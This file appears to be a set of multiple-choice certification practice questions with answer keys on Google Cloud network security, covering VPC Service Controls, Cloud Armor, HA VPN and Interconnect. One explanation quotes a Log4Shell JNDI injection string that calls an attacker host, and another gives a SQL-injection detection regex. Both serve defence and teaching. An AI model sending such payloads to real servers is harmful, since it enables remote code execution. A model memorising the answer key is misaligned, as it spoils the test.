@@ -1,0 +1,477 @@
+[
+ {
+  "id": "S2-402",
+  "domain": "2",
+  "subdomain": "2.3",
+  "sourceTopic": "Private Connectivity",
+  "difficulty": "medium",
+  "question": "What is 'HA VPN troubleshooting' systematic approach?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "HA VPN troubleshooting sequence: (1) VPN gateway status: tunnel UP? IKE established, IPsec SA active? (2) BGP status: session ESTABLISHED? Routes being exchanged? (3) IKE errors: Cloud Logging → VPN logs → AUTHENTICATION_FAILED, NEGOTIATION_FAILED. (4) Config comparison: encryption, DH group, PFS, SA lifetime must match both sides. (5) PSK: exact character match.\n\nElimination: A: Restarting may help temporarily but doesn't diagnose root cause. C: Operators can diagnose most issues independently. D: Tunnel status and BGP status are both needed.",
+  "options": {
+   "A": "Restart the VPN gateway to resolve all issues",
+   "B": "Systematic diagnosis: (1) Check tunnel status in Cloud Console (up/down). (2) Check BGP session status via gcloud compute routers get-status. (3) Check IKE logs in Cloud Logging for Phase 1/Phase 2 errors. (4) Verify PSK matches on both sides. (5) Verify IKE parameters match (encryption, DH group, SA lifetime). (6) Check DPD settings",
+   "C": "Only Google Support can diagnose HA VPN issues",
+   "D": "BGP status is the only metric needed for VPN diagnosis"
+  }
+ },
+ {
+  "id": "S2-403",
+  "domain": "2",
+  "subdomain": "2.2",
+  "sourceTopic": "Boundary Segmentation",
+  "difficulty": "medium",
+  "question": "What is 'VPC-SC Access Context Manager Access Level' role?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "Access Level in VPC-SC: Access Context Manager defines trust conditions. VPC-SC Ingress Rule with Access Level: 'allow SA X from project Y IF they satisfy access_level_corp_network'. Access Level condition: source IP must be in 192.168.0.0/16. Combined: SA must be the right identity AND must come from corporate network. Defense-in-depth.\n\nElimination: A: Access Levels are central to VPC-SC conditional access. C: Access Levels add contextual conditions — IAM still controls resource-level permissions. D: Access Levels work for all principals in VPC-SC.",
+  "options": {
+   "A": "Access Levels are not used with VPC-SC",
+   "B": "Access Levels define conditions (IP range, device policy, user identity) that must be satisfied for cross-perimeter access. When attached to VPC-SC Ingress Rules: an external principal can only access perimeter resources if they ALSO satisfy the Access Level conditions — adds contextual verification beyond just identity",
+   "C": "Access Levels replace IAM for VPC-SC authorization",
+   "D": "Access Levels are only for Workforce Identity Federation"
+  }
+ },
+ {
+  "id": "S2-404",
+  "domain": "2",
+  "subdomain": "2.2",
+  "sourceTopic": "Boundary Segmentation",
+  "difficulty": "hard",
+  "question": "What is 'Cloud DNS CNAME records and VPC-SC' interaction?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "CNAME + VPC-SC config: the VPC-SC DNS CNAME pattern: *.googleapis.com → restricted.googleapis.com (199.36.153.4/30). This CNAME: (1) Routes Google API calls to the restricted VIP. (2) The restricted VIP only serves VPC-SC-compatible APIs. (3) Consumer Google services are blocked at network routing level. CNAME is a network-layer enforcement complementing VPC-SC's API-layer enforcement.\n\nElimination: A: CNAME records are a key component of complete VPC-SC implementation. C: VPC-SC evaluates API calls — not DNS configuration. D: CNAME records are used FOR VPC-SC — not blocked by it.",
+  "options": {
+   "A": "CNAME records bypass VPC-SC",
+   "B": "CNAME records in a Cloud DNS private zone redirect resolution (e.g., *.googleapis.com → restricted.googleapis.com). This is used alongside VPC-SC to route VM traffic to VPC-SC-compliant API endpoints. CNAME records provide network-layer routing that complements VPC-SC's API-layer enforcement",
+   "C": "VPC-SC validates CNAME records automatically",
+   "D": "CNAME records are blocked by VPC-SC"
+  }
+ },
+ {
+  "id": "S2-405",
+  "domain": "2",
+  "subdomain": "2.1",
+  "sourceTopic": "Perimeter Security",
+  "difficulty": "hard",
+  "question": "What is 'Cloud Armor WAF for gRPC APIs'?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "Cloud Armor for gRPC: gRPC uses HTTP/2. Cloud Armor at the Global LB: (1) Rate limiting on gRPC method paths (/com.example.Service/Method). (2) IP blocking, geo-restriction work for all HTTP/2. (3) User-Agent filtering for gRPC clients. Limitation: pre-configured WAF rules (SQLi, XSS) have limited effectiveness against binary Protobuf bodies.\n\nElimination: A: Cloud Armor does protect gRPC via HTTP/2. C: gRPC traffic IS subject to Cloud Armor inspection. D: Same security policy type.",
+  "options": {
+   "A": "Cloud Armor cannot protect gRPC APIs",
+   "B": "Cloud Armor can protect gRPC services via Cloud Endpoints or gRPC backends on the Global HTTPS LB. HTTP/2 WAF inspection applies to gRPC. Rate limiting per method via request path. However, L7 gRPC-specific body parsing is limited compared to REST since gRPC uses binary Protobuf encoding",
+   "C": "gRPC traffic bypasses Cloud Armor WAF inspection",
+   "D": "gRPC requires a separate Cloud Armor policy type"
+  }
+ },
+ {
+  "id": "S2-406",
+  "domain": "2",
+  "subdomain": "2.2",
+  "sourceTopic": "Boundary Segmentation",
+  "difficulty": "expert",
+  "question": "What is 'VPC-SC perimeter deletion prevention' approach?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "Protecting VPC-SC config: (1) IAM Deny Policy: deny accesscontextmanager.servicePerimeters.update for all developers — only authorized security admins can modify. (2) Project lien: prevents deletion of projects inside the perimeter. (3) Regular export: use Terraform state or gcloud export to keep a backup of the perimeter configuration.\n\nElimination: A: VPC-SC perimeters can be modified/deleted by those with sufficient permissions. C: No Google Support needed. D: Perimeters are not automatically backed up.",
+  "options": {
+   "A": "VPC-SC perimeters can be deleted anytime without protection",
+   "B": "Protect VPC-SC configuration: (1) IAM Deny Policy restricting accesscontextmanager.accessPolicies.update for most users — only security team can modify VPC-SC. (2) Project lien on projects inside perimeters. (3) Org Policy constraints limiting who can create/modify access policies. (4) Export perimeter config regularly to IaC for recovery",
+   "C": "Only Google Support can delete VPC-SC perimeters",
+   "D": "VPC-SC perimeters are automatically backed up"
+  }
+ },
+ {
+  "id": "S2-407",
+  "domain": "2",
+  "subdomain": "2.2",
+  "sourceTopic": "Boundary Segmentation",
+  "difficulty": "medium",
+  "question": "What is 'GCP network security architecture review' comprehensive checklist?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "Comprehensive network security review addresses multiple layers: delete default VPC prevents its use by developers. Custom mode prevents auto-subnet creation. No external IPs reduces attack surface. VPC Flow Logs provides visibility. Cloud Armor adds L7 protection. IAP provides zero-trust management access. VPC-SC prevents data exfiltration. DNSSEC prevents DNS spoofing. Cloud IDS detects threats.\n\nElimination: A: External IP check is just one of many controls. C: Peering is one aspect of a broader review. D: Internal resources also need security controls.",
+  "options": {
+   "A": "Only check if external IPs exist on VMs",
+   "B": "Comprehensive checklist: (1) No default VPC. (2) Custom mode VPCs only. (3) Org Policy: no external IPs on VMs. (4) VPC Flow Logs enabled on security subnets. (5) Cloud Armor on all public-facing LBs. (6) IAP for SSH/RDP. (7) VPC-SC for data-sensitive projects. (8) DNSSEC on public zones. (9) Cloud IDS for threat detection. (10) Hierarchical firewall policies for org-wide controls",
+   "C": "Only check VPC peering configuration",
+   "D": "Security review only applies to public-facing resources"
+  }
+ },
+ {
+  "id": "S2-408",
+  "domain": "2",
+  "subdomain": "2.3",
+  "sourceTopic": "Private Connectivity",
+  "difficulty": "hard",
+  "question": "What is 'PSC endpoint reachability' from on-premises via VPN?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "PSC endpoint reachability from on-prem: (1) PSC consumer endpoint: private VPC IP (10.0.0.5 for Cloud Storage API). (2) Cloud Router advertises endpoint subnet to on-prem via BGP. (3) On-prem routes traffic to 10.0.0.5 via VPN tunnel. (4) Traffic reaches Cloud Storage via PSC without traversing public internet. Fully private end-to-end.\n\nElimination: A: PSC endpoints ARE reachable via VPN. C: PSC endpoints are private IPs — no public IP needed. D: PSC endpoints are useful specifically for hybrid/on-premises connectivity.",
+  "options": {
+   "A": "PSC endpoints are not reachable via VPN",
+   "B": "On-premises systems connected via HA VPN or Interconnect CAN reach PSC consumer endpoints. The PSC endpoint is a private IP in your VPC (e.g., 10.0.0.5). Cloud Router advertises the endpoint subnet to on-prem via BGP. On-prem routes traffic to 10.0.0.5 via VPN tunnel — no public internet needed",
+   "C": "PSC endpoints require public IPs to be accessible from on-premises",
+   "D": "PSC endpoints only work within GCP — not for on-premises connectivity"
+  }
+ },
+ {
+  "id": "S2-409",
+  "domain": "2",
+  "subdomain": "2.1",
+  "sourceTopic": "Perimeter Security",
+  "difficulty": "medium",
+  "question": "What is 'Cloud Armor Log4Shell CVE-2021-44228' protection?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "Log4Shell detection: the attack injects ${jndi:ldap://attacker.com/exploit} into HTTP headers (User-Agent, X-Api-Version, etc.). Cloud Armor's log4j WAF rule: matches JNDI lookup patterns including obfuscated variants (${${lower:j}ndi:}). Preview first — observe matches — enforce after validating false positives.\n\nElimination: A: Cloud Armor has a specific pre-configured rule set for Log4Shell. C: Cloud IDS can DETECT at network level; Cloud Armor BLOCKS at LB edge. D: NGFW Enterprise is for inline prevention; Cloud Armor is the primary LB-fronted defense.",
+  "options": {
+   "A": "Cloud Armor cannot detect Log4Shell attacks",
+   "B": "Cloud Armor provides the log4j-v33-stable pre-configured WAF rule set detecting JNDI lookup patterns in HTTP headers, URL path, and request body including obfuscated variants. Deploy in preview mode first to validate false positives, then enforce",
+   "C": "Log4Shell is only detectable by Cloud IDS",
+   "D": "Log4Shell requires Cloud NGFW Enterprise to block"
+  }
+ },
+ {
+  "id": "S2-410",
+  "domain": "2",
+  "subdomain": "2.3",
+  "sourceTopic": "Private Connectivity",
+  "difficulty": "hard",
+  "question": "What is 'Cloud Interconnect BGP timer tuning' for faster failure detection?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "BGP timer tuning: default 90s hold timer → up to 90s to detect failure. Optimized 30s hold timer → up to 30s. BFD: detects link failures in milliseconds independent of BGP — fastest detection method. Configure BFD on Cloud Router for fastest Interconnect failure detection. Shorter timers improve availability — no security impact.\n\nElimination: A: Hold timers and keepalive intervals ARE configurable on Cloud Router. C: Shorter timers improve failure detection speed — no security downside. D: Cloud Router uses defaults unless explicitly configured.",
+  "options": {
+   "A": "BGP timers cannot be changed from defaults",
+   "B": "Default hold timer (90s): up to 90s to detect peer failure. Optimized: hold_timer=30s (keepalives every 10s) reduces detection to ≤30s. BFD (Bidirectional Forwarding Detection): sub-second failure detection — independent lightweight keepalive protocol operating at the link layer",
+   "C": "Shorter BGP timers reduce security",
+   "D": "BGP timers are automatically optimized by Cloud Router"
+  }
+ },
+ {
+  "id": "S2-411",
+  "domain": "2",
+  "subdomain": "2.2",
+  "sourceTopic": "Boundary Segmentation",
+  "difficulty": "hard",
+  "question": "What is 'VPC-SC Cloud Dataflow pipelines' cross-perimeter challenge?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "Dataflow + VPC-SC: Dataflow workers run in the Dataflow project. If that project is outside a perimeter containing BigQuery and GCS: worker SA calls → blocked by VPC-SC. Common dry run violations: dataflow-sa accessing bigquery.googleapis.com, storage.googleapis.com. Fix: add Dataflow project to perimeter or create Ingress Rules.\n\nElimination: A: Dataflow CAN run inside VPC-SC with proper configuration. C: No auto-adaptation. D: With proper configuration, Dataflow + BigQuery works fine.",
+  "options": {
+   "A": "Dataflow cannot run inside VPC-SC perimeters",
+   "B": "Dataflow workers make API calls to read source data (Cloud Storage, BigQuery) and write output. If source/destination is inside a VPC-SC perimeter while Dataflow project is outside: (1) Add Dataflow project to perimeter OR (2) Create Ingress/Egress Rules for Dataflow worker SAs",
+   "C": "Dataflow automatically detects and respects VPC-SC perimeters",
+   "D": "VPC-SC blocks all Dataflow BigQuery operations"
+  }
+ },
+ {
+  "id": "S2-412",
+  "domain": "2",
+  "subdomain": "2.1",
+  "sourceTopic": "Perimeter Security",
+  "difficulty": "hard",
+  "question": "What is 'Cloud Armor Edge Security Policy evaluation location'?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "Edge Security Policy evaluation: earlier than standard Backend Security Policies. Request flow: Internet → Google Edge PoP → EDGE POLICY EVALUATED → CDN cache check → BACKEND POLICY EVALUATED → Backend servers. Edge policy: blocks volumetric DDoS before CDN resources are consumed. Backend policy: more comprehensive WAF for content requests.\n\nElimination: A: Edge Policies evaluated at edge PoP — not at backends. C: CDN cache check happens AFTER edge policy evaluation. D: Works for all IP versions.",
+  "options": {
+   "A": "Edge Security Policies are evaluated at the LB backend",
+   "B": "Edge Security Policies are evaluated at Google's global edge infrastructure (PoP) BEFORE the request enters Google's network — earlier in the pipeline than standard Backend Security Policies, blocking volumetric attacks before they consume any GCP network resources",
+   "C": "Edge Security Policies are evaluated at the CDN cache layer only",
+   "D": "Edge Security Policies only protect IPv6 traffic"
+  }
+ },
+ {
+  "id": "S2-413",
+  "domain": "2",
+  "subdomain": "2.2",
+  "sourceTopic": "Boundary Segmentation",
+  "difficulty": "hard",
+  "question": "What is 'VPC-SC Cloud Monitoring and Logging' interaction?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "Cloud Monitoring/Logging + VPC-SC: when multiple projects (some inside, some outside perimeter) feed metrics/logs to a centralized monitoring project: if monitoring project is inside the perimeter: Ingress Rules for external metric/log writers. If outside: Egress Rules for perimeter projects to export logs/metrics.\n\nElimination: A: Both monitoring.googleapis.com and logging.googleapis.com ARE in the restricted services list. C: No automatic bypass for operational services. D: With proper rules, monitoring and logging work fine.",
+  "options": {
+   "A": "Cloud Monitoring and Logging are not subject to VPC-SC",
+   "B": "Cloud Monitoring and Logging ARE in the VPC-SC restricted services list. Cross-perimeter metric/log export requires Ingress/Egress Rules. External monitoring tools writing to a monitoring project inside the perimeter need Ingress Rules. Perimeter projects exporting logs to external destinations need Egress Rules",
+   "C": "Monitoring and Logging automatically bypass VPC-SC for operational purposes",
+   "D": "VPC-SC completely blocks all monitoring and logging"
+  }
+ },
+ {
+  "id": "S2-414",
+  "domain": "2",
+  "subdomain": "2.1",
+  "sourceTopic": "Perimeter Security",
+  "difficulty": "medium",
+  "question": "What is 'Cloud Armor maximum rules per security policy' limit?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "Rule quota management: (1) Each pre-configured WAF rule set expands to many effective rules. sqli-v33-stable at level 2: ~50+ effective rules. Adding xss, rfi, rce: hundreds more. (2) Plus custom CEL rules, rate limits. Plan: use fewer pre-configured rule sets at appropriate sensitivity. Combine conditions in single rules. Request quota increase for complex deployments.\n\nElimination: A: 1000-rule limit exists. C: 10 is far too restrictive. D: All rule types count.",
+  "options": {
+   "A": "Cloud Armor has no rule limit",
+   "B": "Default maximum: 1000 rules per security policy (including expanded effective rules from pre-configured WAF rulesets). Each pre-configured WAF rule set expands to dozens of effective rules. Combine multiple rule sets + custom rules + rate limiting: can approach the limit. Request quota increases proactively",
+   "C": "Maximum 10 rules per security policy",
+   "D": "Only DENY rules count toward the rule limit"
+  }
+ },
+ {
+  "id": "S2-415",
+  "domain": "2",
+  "subdomain": "2.3",
+  "sourceTopic": "Private Connectivity",
+  "difficulty": "easy",
+  "question": "What is 'Cloud VPN static vs dynamic routing' choice?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "Routing choice: static routing: Classic VPN only. Simple configurations. Each new subnet requires manual updates on both sides. Dynamic routing (BGP): required for HA VPN. New subnets automatically propagated via BGP. ECMP for multiple paths. Failover via BGP convergence. For production: always use dynamic routing with HA VPN.\n\nElimination: A: Dynamic routing strongly recommended for all but simplest configurations. C: Dynamic routing provides significant operational and resilience benefits. D: Routing type doesn't affect throughput.",
+  "options": {
+   "A": "Always use static routing for simplicity",
+   "B": "Static routing (Classic VPN only): manually specify all routes. Use for: simple stable topologies. Dynamic routing (BGP via Cloud Router, required for HA VPN): automatically exchange routes. Use for: complex topologies, frequent subnet additions, HA VPN (mandatory), active/active multi-path routing",
+   "C": "Dynamic routing provides no benefit over static",
+   "D": "Static routing provides higher throughput than dynamic routing"
+  }
+ },
+ {
+  "id": "S2-416",
+  "domain": "2",
+  "subdomain": "2.2",
+  "sourceTopic": "Boundary Segmentation",
+  "difficulty": "medium",
+  "question": "What is 'VPC-SC Access Policy' scope?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "Access Policy scope: ONE per GCP organization. Container for: (1) All VPC-SC service perimeters. (2) All ACM access levels. (3) Authorized access zones. Access Policy management: roles/accesscontextmanager.policyAdmin required. Changes affect all VPC-SC perimeters in the organization — treat as critical shared infrastructure.\n\nElimination: A: Organization-level — one per org. C: Organization-level — not folder-level. D: Org-wide — shared by all admins.",
+  "options": {
+   "A": "Each project has its own Access Policy",
+   "B": "Access Policy is an organization-level resource containing all VPC-SC service perimeters and Access Context Manager access levels for the organization. Only ONE Access Policy per organization. Requires roles/accesscontextmanager.policyAdmin to manage",
+   "C": "Access Policy is created per folder",
+   "D": "Each user has their own Access Policy"
+  }
+ },
+ {
+  "id": "S2-417",
+  "domain": "2",
+  "subdomain": "2.1",
+  "sourceTopic": "Perimeter Security",
+  "difficulty": "medium",
+  "question": "What is 'Cloud Armor Standard vs Managed Protection Plus' feature comparison?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "Tier comparison: Standard: basic WAF + rate limiting + Adaptive Protection (reactive). Managed Protection Plus: Named IP lists (CDN providers, known IPs), enhanced Adaptive Protection (proactive + auto-deploy option), DDoS Response Service (Google engineers), advanced Bot Management (reCAPTCHA Enterprise), premium Threat Intelligence feeds.\n\nElimination: A: Same product — different subscription tiers. C: Available to any GCP customer purchasing the subscription. D: Standard lacks Named IP lists, DDoS Response Service, auto-deploy.",
+  "options": {
+   "A": "They are different products",
+   "B": "Standard tier (pay per request evaluation): pre-configured WAF rules (SQLi, XSS), geo-restriction, custom CEL rules, basic rate limiting, basic Adaptive Protection. Managed Protection Plus (subscription): Named IP lists, enhanced Adaptive Protection with auto-deploy, DDoS Response Service, advanced Bot Management, premium Threat Intelligence",
+   "C": "Google Cloud Armor Enterprise is only available for Enterprise accounts",
+   "D": "Standard Cloud Armor has all features of Managed Protection Plus"
+  }
+ },
+ {
+  "id": "S2-418",
+  "domain": "2",
+  "subdomain": "2.2",
+  "sourceTopic": "Boundary Segmentation",
+  "difficulty": "hard",
+  "question": "What is 'VPC-SC and Org Policy resource location constraint' interaction?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "Layered data governance: Org Policy location constraint: prevents creating BigQuery datasets or GCS buckets outside approved regions (data residency compliance). VPC-SC: prevents authorized users from exfiltrating data from those resources to external projects (data exfiltration prevention). Together: data resides in approved regions AND can only be moved within authorized perimeter.\n\nElimination: A: Complementary controls for different governance aspects. C: They serve different governance purposes. D: Org Policy and VPC-SC are separate enforcement mechanisms.",
+  "options": {
+   "A": "Resource location constraints conflict with VPC-SC",
+   "B": "constraints/gcp.resourceLocations restricts where GCP resources can be created (data residency). VPC-SC controls data flow (exfiltration prevention). They complement each other: location constraint ensures data is stored only in approved regions; VPC-SC ensures data can only be accessed by authorized identities within perimeter boundaries",
+   "C": "VPC-SC replaces resource location constraints",
+   "D": "Resource location constraints are enforced by VPC-SC"
+  }
+ },
+ {
+  "id": "S2-419",
+  "domain": "2",
+  "subdomain": "2.1",
+  "sourceTopic": "Perimeter Security",
+  "difficulty": "medium",
+  "question": "What is 'Cloud DNS split-horizon DNS best practice'?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "Split-horizon implementation: Cloud DNS private zone (for internal VPCs): service.example.com → 10.0.0.5 (internal LB). Cloud DNS public zone (internet): service.example.com → 34.x.x.x (external LB). Benefits: (1) VMs use internal IPs — avoids internet round-trip. (2) Internal hostnames never exposed publicly. (3) Different security policies for internal vs external access paths.\n\nElimination: A: Split-horizon DNS is standard best practice for hybrid and internal applications. C: Split-horizon DNS is a security enhancement. D: Independent of VPC-SC.",
+  "options": {
+   "A": "Split-horizon DNS is not recommended for production",
+   "B": "Best practice: (1) Public zone: service.example.com → external LB IP (34.x.x.x). (2) Private zone (authorized for internal VPCs): service.example.com → internal LB IP (10.0.0.5). VMs get internal IP → efficient routing. External users get public IP. Never expose internal IPs publicly",
+   "C": "Split-horizon DNS creates security vulnerabilities",
+   "D": "Split-horizon DNS requires VPC-SC to function"
+  }
+ },
+ {
+  "id": "S2-420",
+  "domain": "2",
+  "subdomain": "2.1",
+  "sourceTopic": "Perimeter Security",
+  "difficulty": "expert",
+  "question": "What is 'Cloud Armor Adaptive Protection auto-deploy' feature?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "Adaptive Protection auto-deploy: configure confidence_threshold (e.g., 0.9). When attack detected with confidence above threshold: Cloud Armor automatically creates and enforces a new WAF rule. Risk: auto-deploy can block legitimate users if baseline isn't mature. Best practice: run Adaptive Protection for several weeks before enabling auto-deploy.\n\nElimination: A: Auto-deploy IS available in Managed Protection Plus. C: Requires explicit threshold configuration. D: Auto-deploy applies to attack signature rules — not just geo-restriction.",
+  "options": {
+   "A": "Adaptive Protection never automatically deploys rules",
+   "B": "Cloud Armor Managed Protection Plus: Adaptive Protection can automatically deploy suggested rules when attack confidence exceeds a configured threshold (e.g., >90%). No human action required. Use with caution: auto-deploy can cause false positives. Only use after Adaptive Protection has established a reliable baseline (weeks of traffic)",
+   "C": "Auto-deploy requires no configuration",
+   "D": "Auto-deploy is only available for geo-restriction rules"
+  }
+ },
+ {
+  "id": "S2-421",
+  "domain": "2",
+  "subdomain": "2.2",
+  "sourceTopic": "Boundary Segmentation",
+  "difficulty": "hard",
+  "question": "What is 'VPC-SC and VPC Peering interaction'?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "VPC Peering vs VPC-SC: two separate layers: Network layer (VPC Peering): VM in VPC-A can reach VM in VPC-B via private IP. API layer (VPC-SC): SA in VPC-A's project cannot call BigQuery in VPC-B's perimeter unless authorized via Ingress Rule. Even with perfect network connectivity, VPC-SC enforces API access control independently.\n\nElimination: A: VPC Peering doesn't bypass VPC-SC — different layers. C: Peered VPCs are NOT automatically in same perimeter — projects must be explicitly added. D: Fully compatible.",
+  "options": {
+   "A": "VPC Peering bypasses VPC-SC",
+   "B": "VPC Peering does NOT bypass VPC-SC. They operate at different layers. A VM in a peered VPC (outside the perimeter) still cannot access perimeter-protected services via API calls without an Ingress Rule — network connectivity (VPC Peering) is separate from API access authorization (VPC-SC)",
+   "C": "Peered VPCs are automatically inside the same VPC-SC perimeter",
+   "D": "VPC-SC and VPC Peering are incompatible"
+  }
+ },
+ {
+  "id": "S2-422",
+  "domain": "2",
+  "subdomain": "2.1",
+  "sourceTopic": "Perimeter Security",
+  "difficulty": "medium",
+  "question": "What is 'Cloud Armor protecting Cloud Run with Serverless NEG'?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "Cloud Run + Cloud Armor: (1) External HTTPS LB with Serverless NEG pointing to Cloud Run service. (2) Attach Cloud Armor security policy to the backend service. (3) All Cloud Armor WAF, rate limiting, DDoS features apply. (4) For maximum security: configure Cloud Run ingress as 'internal-and-cloud-load-balancing' so only LB traffic is accepted.\n\nElimination: A: Cloud Run CAN be protected by Cloud Armor via Serverless NEG. C: VPC Connector is for egress connectivity — not for Cloud Armor protection. D: Standard Cloud Armor security policy works for Serverless NEG.",
+  "options": {
+   "A": "Cloud Run cannot be protected by Cloud Armor",
+   "B": "Cloud Run exposed via Global External HTTP(S) LB with Serverless NEG: attach Cloud Armor security policy to the backend service (NEG). All Cloud Armor features apply: WAF rules, rate limiting, geo-restriction, bot management. Cloud Run can be configured for internal-only ingress for additional security",
+   "C": "Cloud Run requires VPC Connector before Cloud Armor can protect it",
+   "D": "Serverless NEG requires a separate Cloud Armor product"
+  }
+ },
+ {
+  "id": "S2-423",
+  "domain": "2",
+  "subdomain": "2.3",
+  "sourceTopic": "Private Connectivity",
+  "difficulty": "hard",
+  "question": "What is 'Cloud Interconnect BGP Graceful Restart vs circuit redundancy'?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "Two different failure modes: Software (BGP process restart, maintenance): BGP Graceful Restart maintains forwarding state during restart — peers don't withdraw routes — traffic continues. Hardware (cut fiber, equipment failure): Graceful Restart doesn't help. Dual circuits in active/active: if one physical circuit fails, the other continues. Both mechanisms needed for comprehensive HA.\n\nElimination: A: They address completely different failure modes. C: GR protects against software restarts — not physical failures. D: Dual circuits protect against physical — not software restarts.",
+  "options": {
+   "A": "BGP Graceful Restart is the same as having dual circuits",
+   "B": "BGP Graceful Restart: prevents route withdrawal during BGP router SOFTWARE restart (control plane event) — keeps traffic flowing during brief process restarts. Circuit Redundancy: prevents connectivity loss during HARDWARE failures (link/circuit failure). Both are needed: GR handles software events; dual circuits handle hardware events",
+   "C": "BGP Graceful Restart replaces the need for dual circuits",
+   "D": "Dual circuits make BGP Graceful Restart unnecessary"
+  }
+ },
+ {
+  "id": "S2-424",
+  "domain": "2",
+  "subdomain": "2.2",
+  "sourceTopic": "Boundary Segmentation",
+  "difficulty": "easy",
+  "question": "What is 'VPC-SC enforced mode DENY response code'?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "VPC-SC enforcement response: ENFORCED mode blocking: HTTP 403 Forbidden (or gRPC PERMISSION_DENIED). Error: 'Request is prohibited by organization's policy.' Cloud Audit Log records violation details. Applications using GCP client libraries: they raise a PermissionDenied exception. Application error handling should be aware of this pattern during enforcement transition.\n\nElimination: A: 403 PERMISSION_DENIED is correct — not 401. C: 500 indicates server error — not policy enforcement. D: 404 indicates not found.",
+  "options": {
+   "A": "VPC-SC returns HTTP 401 when blocking requests",
+   "B": "VPC-SC returns HTTP 403 (PERMISSION_DENIED) with gRPC status code PERMISSION_DENIED when a cross-perimeter API call is blocked in enforced mode. Error message: 'Request is prohibited by organization's policy.' In dry run mode: the call is allowed but the 403 is logged",
+   "C": "VPC-SC returns HTTP 500 when blocking requests",
+   "D": "VPC-SC returns HTTP 404 when blocking requests"
+  }
+ },
+ {
+  "id": "S2-425",
+  "domain": "2",
+  "subdomain": "2.1",
+  "sourceTopic": "Perimeter Security",
+  "difficulty": "medium",
+  "question": "What is 'Cloud Armor WAF for SQL injection in query parameters'?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "SQLi in query parameters: pre-configured sqli-stable rule inspects all input vectors: URL path, query string, headers, request body. Custom CEL for specific patterns: request.query.matches for known injection patterns. Case-insensitive matching recommended: request.query.lower().matches().\n\nElimination: A: Cloud Armor CEL and pre-configured rules both inspect query parameters. C: SQLi can be in query params, headers, or body — all inspected. D: Pre-configured rules ARE comprehensive including query parameters.",
+  "options": {
+   "A": "Cloud Armor cannot inspect URL query parameters",
+   "B": "Pre-configured sqli-v33-stable WAF rule automatically inspects URL path, query string parameters, request headers, and request body. Custom CEL: request.query.matches('(?i).*(union.*select|select.*from|drop.*table).*') for specific patterns. Pre-configured rules are recommended for comprehensive coverage",
+   "C": "SQL injection in query parameters requires body inspection only",
+   "D": "Pre-configured SQLi rules don't cover query parameters"
+  }
+ },
+ {
+  "id": "S2-426",
+  "domain": "2",
+  "subdomain": "2.3",
+  "sourceTopic": "Private Connectivity",
+  "difficulty": "medium",
+  "question": "What is 'Cloud NAT logging for compliance audit trail'?",
+  "correctAnswers": [
+   "B"
+  ],
+  "selectionCount": 1,
+  "sourceExplanation": "Cloud NAT compliance logging: LOG_ALL records both successful translations and errors. Each log entry: src_ip, src_port, nat_ip, nat_port, dest_ip, timestamp. For compliance: configure LOG_ALL + Cloud Logging retention policy + export to BigQuery for long-term analysis. Provides immutable audit trail of all outbound connections.\n\nElimination: A: Cloud NAT logging provides detailed network activity records suitable for compliance. C: LOG_ALL records ALL translations, not just errors. D: Cloud Logging is a GCP-native compliance-grade logging solution.",
+  "options": {
+   "A": "Cloud NAT logging cannot meet compliance requirements",
+   "B": "Cloud NAT with LOG_ALL or LOG_TRANSLATIONS_ONLY: every NAT translation logged with original VM IP:port, NAT IP:port, destination IP:port, timestamp. Proves which VM made which outbound connection at what time — satisfying compliance requirements for network activity logging (PCI-DSS 10.x, HIPAA)",
+   "C": "Cloud NAT logs only record errors — insufficient for compliance",
+   "D": "Compliance-grade NAT logging requires a third-party tool"
+  }
+ }
+]
